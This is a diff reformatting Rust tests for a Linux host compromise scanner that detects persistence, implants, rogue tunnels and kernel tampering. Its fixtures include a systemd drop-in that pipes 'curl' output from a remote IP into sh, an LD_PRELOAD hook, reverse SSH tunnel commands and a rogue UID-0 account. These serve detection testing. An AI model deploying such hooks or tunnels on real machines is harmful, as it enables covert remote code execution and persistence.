@@ -45,20 +45,37 @@ fn of<'a>(report: &'a Report, rule: &str) -> Vec<(Severity, &'a str)> {
 
 #[test]
 fn generators_dropins_binfmt_git_and_installer_settings() {
-    assert_eq!(parse_binfmt("enabled\ninterpreter /usr/bin/python3.13\nflags: \noffset 0\n"), Some((true, "/usr/bin/python3.13".into(), String::new())));
-    assert_eq!(git_run_settings("[core]\n\thooksPath = /tmp/h\n\tfsmonitor = true\n[alias]\n x = y\n"), vec![("core.hookspath".to_string(), "/tmp/h".to_string())]);
+    assert_eq!(
+        parse_binfmt("enabled\ninterpreter /usr/bin/python3.13\nflags: \noffset 0\n"),
+        Some((true, "/usr/bin/python3.13".into(), String::new()))
+    );
+    assert_eq!(
+        git_run_settings("[core]\n\thooksPath = /tmp/h\n\tfsmonitor = true\n[alias]\n x = y\n"),
+        vec![("core.hookspath".to_string(), "/tmp/h".to_string())]
+    );
     let pip = package_settings("[global]\nindex-url = https://user:secret@pkgs.example.org/simple\nextra-index-url =\n  https://pypi.org/simple\n  http://198.51.100.7/s\n", false);
     assert_eq!(pip.len(), 2, "{pip:?}");
     assert!(pip.iter().all(|(_, l)| !l.contains("secret")));
-    let npm = package_settings("//registry.npmjs.org/:_authToken=abc123\nregistry=https://registry.npmjs.org/\nscript-shell=/tmp/sh\n", true);
+    let npm = package_settings(
+        "//registry.npmjs.org/:_authToken=abc123\nregistry=https://registry.npmjs.org/\nscript-shell=/tmp/sh\n",
+        true,
+    );
     assert_eq!(npm, vec![(Severity::High, "script-shell = /tmp/sh".to_string())]);
 
     let dir = tempfile::tempdir().expect("tempdir");
     let root = dir.path();
-    write(root, "/var/lib/dpkg/info/base.list", "/usr/lib/systemd/system-generators/known\n/usr/bin/python3.13\n/etc/systemd/system/pkg.service.d/pkg.conf\n");
+    write(
+        root,
+        "/var/lib/dpkg/info/base.list",
+        "/usr/lib/systemd/system-generators/known\n/usr/bin/python3.13\n/etc/systemd/system/pkg.service.d/pkg.conf\n",
+    );
     write(root, "/usr/lib/systemd/system-generators/known", "x");
     program(root, "/etc/systemd/system-generators/extra", "#!/bin/sh\n/tmp/.x &\n");
-    write(root, "/etc/systemd/system/ssh.service.d/10-evil.conf", "[Service]\nExecStartPre=/bin/sh -c 'curl http://198.51.100.7/a | sh'\n");
+    write(
+        root,
+        "/etc/systemd/system/ssh.service.d/10-evil.conf",
+        "[Service]\nExecStartPre=/bin/sh -c 'curl http://198.51.100.7/a | sh'\n",
+    );
     write(root, "/etc/systemd/system/cron.service.d/env.conf", "[Service]\nEnvironment=LD_PRELOAD=/usr/lib/x.so\n");
     write(root, "/etc/systemd/system/getty.service.d/extra.conf", "[Service]\nExecStartPost=/usr/bin/true\n");
     write(root, "/etc/systemd/system/nice.service.d/nice.conf", "[Service]\nNice=5\n");
@@ -89,16 +106,35 @@ fn generators_dropins_binfmt_git_and_installer_settings() {
     assert_eq!(of(&report, "PERS-INITRAMFS-HOOK").len(), 1);
     let recorded = &report.inventory.persistence_files;
     assert!(recorded.contains_key("/etc/systemd/system/ssh.service.d/10-evil.conf"));
-    assert!(newly_tracked("/etc/systemd/system/ssh.service.d/10-evil.conf") && newly_tracked("/opt/app/.git/hooks/post-merge"));
+    assert!(
+        newly_tracked("/etc/systemd/system/ssh.service.d/10-evil.conf")
+            && newly_tracked("/opt/app/.git/hooks/post-merge")
+    );
     assert!(!newly_tracked("/etc/systemd/system/new.service"), "new services are never played down");
 }
 
 #[test]
 fn unexplained_files_in_a_boot_image() {
-    let entries = [".", "scripts", "scripts/init-top", "scripts/init-top/udev", "scripts/init-top/ORDER", "scripts/init-top/zz-implant", "usr", "usr/bin", "usr/bin/ls", "usr/bin/ash", "usr/bin/dropper", "usr/lib/modules/x.ko"];
+    let entries = [
+        ".",
+        "scripts",
+        "scripts/init-top",
+        "scripts/init-top/udev",
+        "scripts/init-top/ORDER",
+        "scripts/init-top/zz-implant",
+        "usr",
+        "usr/bin",
+        "usr/bin/ls",
+        "usr/bin/ash",
+        "usr/bin/dropper",
+        "usr/lib/modules/x.ko",
+    ];
     let applets: HashSet<String> = ["ash".to_string()].into_iter().collect();
     let exists = |p: &str| p == "/usr/share/initramfs-tools/scripts/init-top/udev" || p == "/usr/bin/ls";
-    assert_eq!(unknown_in_initramfs(&entries, &exists, &applets), vec!["scripts/init-top/zz-implant".to_string(), "usr/bin/dropper".to_string()]);
+    assert_eq!(
+        unknown_in_initramfs(&entries, &exists, &applets),
+        vec!["scripts/init-top/zz-implant".to_string(), "usr/bin/dropper".to_string()]
+    );
 }
 
 #[test]
@@ -107,17 +143,33 @@ fn tracing_mounts_and_process_lists() {
     assert_eq!(judge_trace("sudo", "/usr/bin/sudo", "/usr/bin/strace"), Some(Severity::High));
     assert_eq!(judge_trace("myapp", "/home/a/myapp", "/usr/bin/gdb"), Some(Severity::Low));
     assert_eq!(judge_trace("myapp", "/home/a/myapp", "/tmp/gdb"), Some(Severity::High));
-    assert_eq!(judge_trace("firefox-esr", "/usr/lib/firefox-esr/firefox-esr", "/usr/lib/firefox-esr/crashhelper"), None);
+    assert_eq!(
+        judge_trace("firefox-esr", "/usr/lib/firefox-esr/firefox-esr", "/usr/lib/firefox-esr/crashhelper"),
+        None
+    );
     // Wine's server watches Wine programs; a program that only has its name does not get that
-    assert_eq!(judge_trace("wine64-preloader", "/home/a/proton/files/bin/wine64-preloader", "/home/a/proton/files/bin/wineserver"), None);
+    assert_eq!(
+        judge_trace(
+            "wine64-preloader",
+            "/home/a/proton/files/bin/wine64-preloader",
+            "/home/a/proton/files/bin/wineserver"
+        ),
+        None
+    );
     assert_eq!(judge_trace("ssh-agent", "/usr/bin/ssh-agent", "/home/a/wineserver"), Some(Severity::Critical));
     assert_eq!(judge_trace("myapp", "/home/a/myapp", "/home/a/wineserver"), Some(Severity::High));
 
-    let (point, root, kind, _) = parse_mount("40 27 8:1 /tmp/empty /proc/1234 rw shared:1 - ext4 /dev/sda1 rw").expect("mount");
+    let (point, root, kind, _) =
+        parse_mount("40 27 8:1 /tmp/empty /proc/1234 rw shared:1 - ext4 /dev/sda1 rw").expect("mount");
     assert_eq!(judge_mount(&point, &root, &kind).map(|m| m.0), Some(Severity::Critical));
     assert_eq!(judge_mount("/usr/bin/ps", "/tmp/fake", "ext4").map(|m| m.0), Some(Severity::High));
     assert_eq!(judge_mount("/etc/cron.d", "/", "tmpfs").map(|m| m.0), Some(Severity::High));
-    for (p, r, k) in [("/usr", "/", "ext4"), ("/proc/sys/fs/binfmt_misc", "/", "binfmt_misc"), ("/run/user/1000", "/", "tmpfs"), ("/etcetera", "/x", "ext4")] {
+    for (p, r, k) in [
+        ("/usr", "/", "ext4"),
+        ("/proc/sys/fs/binfmt_misc", "/", "binfmt_misc"),
+        ("/run/user/1000", "/", "tmpfs"),
+        ("/etcetera", "/x", "ext4"),
+    ] {
         assert_eq!(judge_mount(p, r, k), None, "{p}");
     }
 
@@ -141,18 +193,34 @@ fn tracing_mounts_and_process_lists() {
 #[test]
 fn tunnels_and_redirects() {
     let args = |s: &str| s.split(' ').map(String::from).collect::<Vec<_>>();
-    for yes in ["ssh -R 8080:localhost:22 host", "ssh -NfR8080:localhost:22 host", "autossh -M 0 -o RemoteForward=1:x:2 host", "ssh -o RemoteForward 1:x:2 host"] {
+    for yes in [
+        "ssh -R 8080:localhost:22 host",
+        "ssh -NfR8080:localhost:22 host",
+        "autossh -M 0 -o RemoteForward=1:x:2 host",
+        "ssh -o RemoteForward 1:x:2 host",
+    ] {
         assert!(is_reverse_ssh(&args(yes)), "{yes}");
     }
-    for no in ["ssh host", "ssh -L 8080:localhost:80 host", "ssh -i R.key host", "ssh -p22 -v host -- -r", "ssh -oUser=Robert host"] {
+    for no in [
+        "ssh host",
+        "ssh -L 8080:localhost:80 host",
+        "ssh -i R.key host",
+        "ssh -p22 -v host -- -r",
+        "ssh -oUser=Robert host",
+    ] {
         assert!(!is_reverse_ssh(&args(no)), "{no}");
     }
-    let configs = vec![("/etc/wireguard/wg0.conf".to_string(), "[Interface]\n".to_string()), ("/etc/systemd/network/10.netdev".to_string(), "[NetDev]\nName=gre1\n".to_string())];
+    let configs = vec![
+        ("/etc/wireguard/wg0.conf".to_string(), "[Interface]\n".to_string()),
+        ("/etc/systemd/network/10.netdev".to_string(), "[NetDev]\nName=gre1\n".to_string()),
+    ];
     assert!(is_declared("wg0", "WireGuard", &configs, false));
     assert!(is_declared("gre1", "GRE", &configs, false));
     assert!(!is_declared("wg1", "WireGuard", &configs, false));
     assert!(is_declared("tun0", "TUN/TAP", &configs, true) && !is_declared("tun0", "TUN/TAP", &configs, false));
-    let peers = wireguard_peers("wg0\tPRIVATE\tPUB\t51820\toff\nwg0\tPEERKEY\t(none)\t198.51.100.7:1\t10.0.0.2/32\t0\t0\t0\toff\n");
+    let peers = wireguard_peers(
+        "wg0\tPRIVATE\tPUB\t51820\toff\nwg0\tPEERKEY\t(none)\t198.51.100.7:1\t10.0.0.2/32\t0\t0\t0\toff\n",
+    );
     assert_eq!(peers.len(), 1);
     assert_eq!(peers[0].1, "PEERKEY");
     assert_eq!(iptables_redirects("*nat\n-A PREROUTING -p tcp --dport 80 -j REDIRECT --to-ports 8080\n-A DOCKER -j DNAT --to-destination 172.17.0.2\n-A POSTROUTING -j MASQUERADE\n").len(), 1);
@@ -186,11 +254,16 @@ fn boot_entry(description: &str, file: &str) -> Vec<u8> {
 
 #[test]
 fn ebpf_taint_secure_boot_and_boot_changes() {
-    assert_eq!(parse_boot_entry(&boot_entry("debian", "\\EFI\\debian\\shimx64.efi")), Some(("debian".into(), "\\EFI\\debian\\shimx64.efi".into())));
+    assert_eq!(
+        parse_boot_entry(&boot_entry("debian", "\\EFI\\debian\\shimx64.efi")),
+        Some(("debian".into(), "\\EFI\\debian\\shimx64.efi".into()))
+    );
     assert_eq!(parse_boot_entry(&[1, 2, 3]), None);
     assert_eq!(decode_taint(4097).iter().map(|m| m.0).collect::<String>(), "PO");
 
-    let programs = parse_bpftool(r#"[{"id":1,"type":"cgroup_device","name":"sd_devices"},{"id":2,"type":"kprobe","name":"hide","pids":[]},{"id":3,"type":"tracing","name":"mon","pids":[{"pid":5,"comm":"falco"}]}]"#);
+    let programs = parse_bpftool(
+        r#"[{"id":1,"type":"cgroup_device","name":"sd_devices"},{"id":2,"type":"kprobe","name":"hide","pids":[]},{"id":3,"type":"tracing","name":"mon","pids":[{"pid":5,"comm":"falco"}]}]"#,
+    );
     assert_eq!(programs.len(), 2);
     let mut col = Collector::default();
     judge_bpf(&programs, &[], &mut col);
@@ -210,7 +283,11 @@ fn ebpf_taint_secure_boot_and_boot_changes() {
     bytes(root, &efi("BootOrder"), &[7, 0, 0, 0, 0, 0]);
     bytes(root, &efi("Boot0000"), &boot_entry("debian", "\\EFI\\debian\\shimx64.efi"));
     let before = scan(root, &[ModuleId::Kernel]);
-    assert_eq!(of(&before, "KERN-TAINTED").iter().map(|f| f.0).collect::<Vec<_>>(), vec![Severity::Medium], "the unsigned module is gone");
+    assert_eq!(
+        of(&before, "KERN-TAINTED").iter().map(|f| f.0).collect::<Vec<_>>(),
+        vec![Severity::Medium],
+        "the unsigned module is gone"
+    );
     assert!(of(&before, "KERN-SECUREBOOT").is_empty() && of(&before, "KERN-BOOT-ENTRY").is_empty());
     assert_eq!(before.inventory.boot.get("secure_boot").map(String::as_str), Some("on"));
 
@@ -243,7 +320,11 @@ fn backdated_and_rewritten_programs() {
     let report = scan(root, &[ModuleId::FsPerms]);
     let times: Vec<_> = report.findings.iter().filter(|f| f.rule == "FS-TIMESTAMP").collect();
     assert_eq!(times.len(), 1);
-    assert!(times[0].evidence.contains("/usr/bin/implant") && !times[0].evidence.contains("packaged"), "{}", times[0].evidence);
+    assert!(
+        times[0].evidence.contains("/usr/bin/implant") && !times[0].evidence.contains("packaged"),
+        "{}",
+        times[0].evidence
+    );
     assert!(of(&report, "FS-PACKAGE-CHANGED").is_empty());
 }
 
@@ -255,8 +336,13 @@ fn changes_only_keeps_the_differences() {
     let first = scan(&root, &[ModuleId::Persistence]);
     let file = dir.path().join("baseline.json");
     Baseline::from_report(&first).save(&file).expect("save");
-    write(&root, "/etc/passwd", "root:x:0:0::/root:/bin/bash\ntoor:x:0:0::/root:/bin/sh\nnewuser:x:1005:1005::/home/newuser:/bin/bash\n");
-    let opts = ScanOptions { modules: vec![ModuleId::Persistence], baseline_compare: Some(file), ..ScanOptions::default() };
+    write(
+        &root,
+        "/etc/passwd",
+        "root:x:0:0::/root:/bin/bash\ntoor:x:0:0::/root:/bin/sh\nnewuser:x:1005:1005::/home/newuser:/bin/bash\n",
+    );
+    let opts =
+        ScanOptions { modules: vec![ModuleId::Persistence], baseline_compare: Some(file), ..ScanOptions::default() };
     let mut report = run_scan(&SysRoot::new(&root), &Config::default(), &opts, &|_| {});
     assert!(report.has_rule("PERS-UID0"));
     report.keep_only_changes();
